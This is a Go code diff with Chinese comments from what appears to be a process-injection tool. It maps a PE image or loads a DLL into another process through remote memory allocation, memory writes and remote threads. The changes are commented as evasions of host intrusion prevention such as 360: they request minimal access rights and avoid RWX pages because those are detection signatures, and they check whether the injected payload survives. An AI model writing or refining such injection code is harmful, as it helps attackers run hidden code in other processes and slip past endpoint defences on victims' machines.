@@ -28,7 +28,9 @@ const (
 	reflPageRWX    = 0x40
 	th32csSnapMod  = 0x00000008
 	th32csSnapMod3 = 0x00000010
-	reflProcessAll = 0x1F0FFF
+	// 最小权限集：PROCESS_ALL_ACCESS 是 HIPS（360 等）拦截远程注入的高危特征，
+	// 注入只需要 查询/读/写/远程线程 四类权限。
+	reflProcessAll = 0x0002 | 0x0400 | 0x0008 | 0x0020 | 0x0010
 	maxDLLName     = 256
 )
 
@@ -287,16 +289,16 @@ func localProcAddr(dllName, procName string, ordinal uint16) (uint64, error) {
 // 用 psapi 的 EnumProcessModules + GetModuleBaseNameW：Windows 7 可用，且不需要
 // 自己定义 Toolhelp 模块快照结构。
 func remoteModuleBase(pid uint32, dllName string) uint64 {
-	proc, _, _ := reflOpenProcess.Call(reflProcessAll, 0, uintptr(pid))
-	if proc == 0 {
+	proc, err := winOpenProcess(pid, reflProcessAll)
+	if err != nil {
 		return 0
 	}
-	defer reflCloseHandle.Call(proc)
+	defer syscall.CloseHandle(proc)
 	want := baseName(dllName)
 	const maxModules = 512
 	mods := make([]uintptr, maxModules)
 	var needed uintptr
-	ok, _, _ := reflEnumProcessModules.Call(proc, uintptr(unsafe.Pointer(&mods[0])), uintptr(len(mods)*8), uintptr(unsafe.Pointer(&needed)))
+	ok, _, _ := reflEnumProcessModules.Call(uintptr(proc), uintptr(unsafe.Pointer(&mods[0])), uintptr(len(mods)*8), uintptr(unsafe.Pointer(&needed)))
 	if ok == 0 {
 		return 0
 	}
@@ -309,7 +311,7 @@ func remoteModuleBase(pid uint32, dllName string) uint64 {
 		if mods[i] == 0 {
 			continue
 		}
-		copied, _, _ := reflGetModuleBaseNameW.Call(proc, mods[i], uintptr(unsafe.Pointer(&buf[0])), uintptr(len(buf)))
+		copied, _, _ := reflGetModuleBaseNameW.Call(uintptr(proc), mods[i], uintptr(unsafe.Pointer(&buf[0])), uintptr(len(buf)))
 		if copied == 0 {
 			continue
 		}
@@ -387,7 +389,7 @@ func appendU64(dst []byte, v uint64) []byte {
 }
 
 // remoteLoadLibrary 在目标进程内调用 LoadLibraryA 加载 DLL，返回模块基址。
-func remoteLoadLibrary(pid uint32, dllName string, procHandle uintptr) (uint64, error) {
+func remoteLoadLibrary(pid uint32, dllName string, procHandle syscall.Handle) (uint64, error) {
 	name := []byte(dllName)
 	name = append(name, 0)
 	// 目标进程 kernel32!LoadLibraryA 地址
@@ -403,36 +405,34 @@ func remoteLoadLibrary(pid uint32, dllName string, procHandle uintptr) (uint64, 
 	remoteLL := k32Remote + (uint64(localLL.Addr()) - localK32)
 
 	const scratchSize = 0x1000
-	mem, _, callErr := reflVirtualAllocEx.Call(procHandle, 0, scratchSize, reflMemCommit|reflMemReserve, reflPageRWX)
-	if mem == 0 {
-		return 0, fmt.Errorf("远程分配失败：%v", callErr)
+	mem, err := winAllocRemote(procHandle, scratchSize, injPageReadWrite)
+	if err != nil {
+		return 0, fmt.Errorf("远程分配失败：%v", err)
 	}
-	defer reflVirtualFreeEx.Call(procHandle, mem, 0, reflMemRelease)
+	defer winFreeRemote(procHandle, mem, scratchSize)
 	namePtr := uint64(mem)
 	outPtr := namePtr + 0x400
 	codePtr := namePtr + 0x480
-	var written uintptr
-	ok, _, callErr := reflWriteProcessMem.Call(procHandle, uintptr(namePtr), uintptr(unsafe.Pointer(&name[0])), uintptr(len(name)), uintptr(unsafe.Pointer(&written)))
-	if ok == 0 {
-		return 0, fmt.Errorf("写入 DLL 名失败：%v", callErr)
+	if err := winWriteRemote(procHandle, uintptr(namePtr), name); err != nil {
+		return 0, fmt.Errorf("写入 DLL 名失败：%v", err)
 	}
 	code := stubLoadLibrary(remoteLL, namePtr, outPtr)
-	ok, _, callErr = reflWriteProcessMem.Call(procHandle, uintptr(codePtr), uintptr(unsafe.Pointer(&code[0])), uintptr(len(code)), uintptr(unsafe.Pointer(&written)))
-	if ok == 0 {
-		return 0, fmt.Errorf("写入 LoadLibrary stub 失败：%v", callErr)
+	if err := winWriteRemote(procHandle, uintptr(codePtr), code); err != nil {
+		return 0, fmt.Errorf("写入 LoadLibrary stub 失败：%v", err)
 	}
-	var tid uint32
-	th, _, callErr := reflCreateRemoteThred.Call(procHandle, 0, 0, uintptr(codePtr), 0, 0, uintptr(unsafe.Pointer(&tid)))
-	if th == 0 {
-		return 0, fmt.Errorf("远程线程创建失败：%v", callErr)
+	if _, err := winProtectRemote(procHandle, uintptr(codePtr), uintptr(len(code)), injPageExecuteRead); err != nil {
+		return 0, fmt.Errorf("设置 stub 执行权限失败：%v", err)
 	}
-	defer reflCloseHandle.Call(th)
-	reflWaitForSingle.Call(th, 10000)
+	winFlushInstructionCache(procHandle)
+	th, err := winCreateRemoteThread(procHandle, uintptr(codePtr))
+	if err != nil {
+		return 0, fmt.Errorf("远程线程创建失败：%v", err)
+	}
+	defer syscall.CloseHandle(th)
+	winWaitThread(th, 10000)
 	var out [8]byte
-	var read uintptr
-	ok, _, callErr = reflReadProcessMem.Call(procHandle, uintptr(outPtr), uintptr(unsafe.Pointer(&out[0])), 8, uintptr(unsafe.Pointer(&read)))
-	if ok == 0 {
-		return 0, fmt.Errorf("读取 LoadLibrary 结果失败：%v", callErr)
+	if err := winReadRemote(procHandle, uintptr(outPtr), out[:]); err != nil {
+		return 0, fmt.Errorf("读取 LoadLibrary 结果失败：%v", err)
 	}
 	base := binary.LittleEndian.Uint64(out[:])
 	if base == 0 {
@@ -458,15 +458,16 @@ func injectPE(pid uint32, peData []byte, allowLocalDLLFallback bool) (threadAliv
 	if err != nil {
 		return false, err
 	}
-	proc, _, callErr := reflOpenProcess.Call(reflProcessAll, 0, uintptr(pid))
-	if proc == 0 {
-		return false, fmt.Errorf("打开目标进程失败：%v", callErr)
+	proc, err := winOpenProcess(pid, reflProcessAll)
+	if err != nil {
+		return false, fmt.Errorf("打开目标进程失败：%v", err)
 	}
-	defer reflCloseHandle.Call(proc)
+	defer syscall.CloseHandle(proc)
 
-	mem, _, callErr := reflVirtualAllocEx.Call(proc, 0, uintptr(img.sizeOfImage), reflMemCommit|reflMemReserve, reflPageRWX)
-	if mem == 0 {
-		return false, fmt.Errorf("远程映像分配失败：%v", callErr)
+	// 先以 RW 写入，再按节改成最终保护：远程 RWX 分配是 HIPS 的强特征。
+	mem, err := winAllocRemote(proc, uintptr(img.sizeOfImage), injPageReadWrite)
+	if err != nil {
+		return false, fmt.Errorf("远程映像分配失败：%v", err)
 	}
 	remoteBase := uint64(mem)
 
@@ -496,26 +497,54 @@ func injectPE(pid uint32, peData []byte, allowLocalDLLFallback bool) (threadAliv
 	if err != nil {
 		return false, err
 	}
-	var written uintptr
-	ok, _, callErr := reflWriteProcessMem.Call(proc, mem, uintptr(unsafe.Pointer(&imageBytes[0])), uintptr(len(imageBytes)), uintptr(unsafe.Pointer(&written)))
-	if ok == 0 || written != uintptr(len(imageBytes)) {
-		return false, fmt.Errorf("写入远端映像失败：%v（%d/%d）", callErr, written, len(imageBytes))
+	if err := winWriteRemote(proc, mem, imageBytes); err != nil {
+		return false, fmt.Errorf("写入远端映像失败：%v", err)
 	}
+	// 按节恢复保护：可执行节 RX、可写节 RW、其余 R；PE 头页只读。
+	if err := protectRemoteImage(proc, remoteBase, img); err != nil {
+		return false, fmt.Errorf("设置远端映像保护失败：%v", err)
+	}
+	winFlushInstructionCache(proc)
 	entry := remoteBase + uint64(img.entryRVA)
-	var tid uint32
-	th, _, callErr := reflCreateRemoteThred.Call(proc, 0, 0, uintptr(entry), 0, 0, uintptr(unsafe.Pointer(&tid)))
-	if th == 0 {
-		return false, fmt.Errorf("创建入口线程失败：%v", callErr)
+	th, err := winCreateRemoteThread(proc, uintptr(entry))
+	if err != nil {
+		return false, fmt.Errorf("创建入口线程失败：%v", err)
 	}
-	defer reflCloseHandle.Call(th)
+	defer syscall.CloseHandle(th)
 	// 等 2 秒：线程仍在跑说明载荷已接管；立即退出说明载荷崩溃/入口返回。
-	r, _, _ := reflWaitForSingle.Call(th, 2000)
-	if r == 0x102 { // WAIT_TIMEOUT
+	if !winWaitThread(th, 2000) { // 超时 = 线程还活着
 		return true, nil
 	}
-	var code uint32
-	reflGetExitCodeThread.Call(th, uintptr(unsafe.Pointer(&code)))
-	return false, fmt.Errorf("注入线程已退出（exit=0x%X），载荷未能存活", code)
+	return false, fmt.Errorf("注入线程已退出（exit=0x%X），载荷未能存活", winThreadExitCode(th))
+}
+
+// protectRemoteImage 按 PE 节的 Characteristics 设置远端映像页保护。
+func protectRemoteImage(proc syscall.Handle, remoteBase uint64, img *peImage) error {
+	const (
+		imageScnMemExecute = 0x20000000
+		imageScnMemWrite   = 0x80000000
+	)
+	if img.sizeOfHdrs > 0 {
+		if _, err := winProtectRemote(proc, uintptr(remoteBase), uintptr(img.sizeOfHdrs), injPageReadOnly); err != nil {
+			return err
+		}
+	}
+	for _, s := range img.sections {
+		if s.Size == 0 || s.VirtualAddress == 0 {
+			continue
+		}
+		prot := uint32(injPageReadOnly)
+		switch {
+		case s.Characteristics&imageScnMemExecute != 0:
+			prot = injPageExecuteRead
+		case s.Characteristics&imageScnMemWrite != 0:
+			prot = injPageReadWrite
+		}
+		if _, err := winProtectRemote(proc, uintptr(remoteBase)+uintptr(s.VirtualAddress), uintptr(s.Size), prot); err != nil {
+			return err
+		}
+	}
+	return nil
 }
 
 // createSuspendedProcess 以指定映像路径创建一个挂起的新进程（隐藏窗口）。
